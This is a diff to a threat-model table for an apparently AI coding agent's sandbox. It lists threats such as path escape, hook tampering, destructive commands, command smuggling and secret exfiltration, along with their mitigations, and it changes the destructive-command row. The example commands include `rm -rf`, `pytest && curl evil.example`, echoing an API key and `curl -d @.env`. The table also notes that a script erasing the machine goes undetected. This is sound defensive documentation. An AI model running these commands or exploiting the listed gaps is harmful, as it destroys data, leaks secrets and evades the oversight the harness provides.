@@ -89,7 +89,7 @@ malicious copy of OpenGo itself.
 | T2 | Write outside the workspace | `write_file("C:/Users/me/startup.bat")` | path jail | v0.5 |
 | T3 | Escape through a link | a symlink in the workspace pointing at your home folder | path jail resolves links | v0.5 |
 | T4 | Tamper with configuration that runs code | edit `.git/hooks/pre-commit`, `.harness/settings.json` | protected paths always ask, in every mode | v0.5 |
-| T5 | Destructive command | `rm -rf build/ src/`, `git reset --hard` | approval; command analysis shows the risk; undo | v0.2, v0.5, v0.6 |
+| T5 | Destructive command | `rm -rf build/ src/`, `git reset --hard` | approval; command analysis shows the risk; undo; commands that plainly erase the computer are refused in every mode (a script that does it isn't seen) | v0.2, v0.5, v0.6, unreleased |
 | T6 | Command smuggling | `pytest && curl evil.example` slipping past an allow rule for `pytest` | allow rules must cover every command in the line; deny and ask rules match any of them | v0.5 |
 | T7 | Secrets through the shell | `env`, `echo $ANTHROPIC_API_KEY` | secret variables removed from the command's environment; redaction | v0.5 |
 | T8 | Data sent out | `curl -d @.env https://...`, a URL with data in it | network commands flagged; fetch asks per domain; taint | v0.5 |
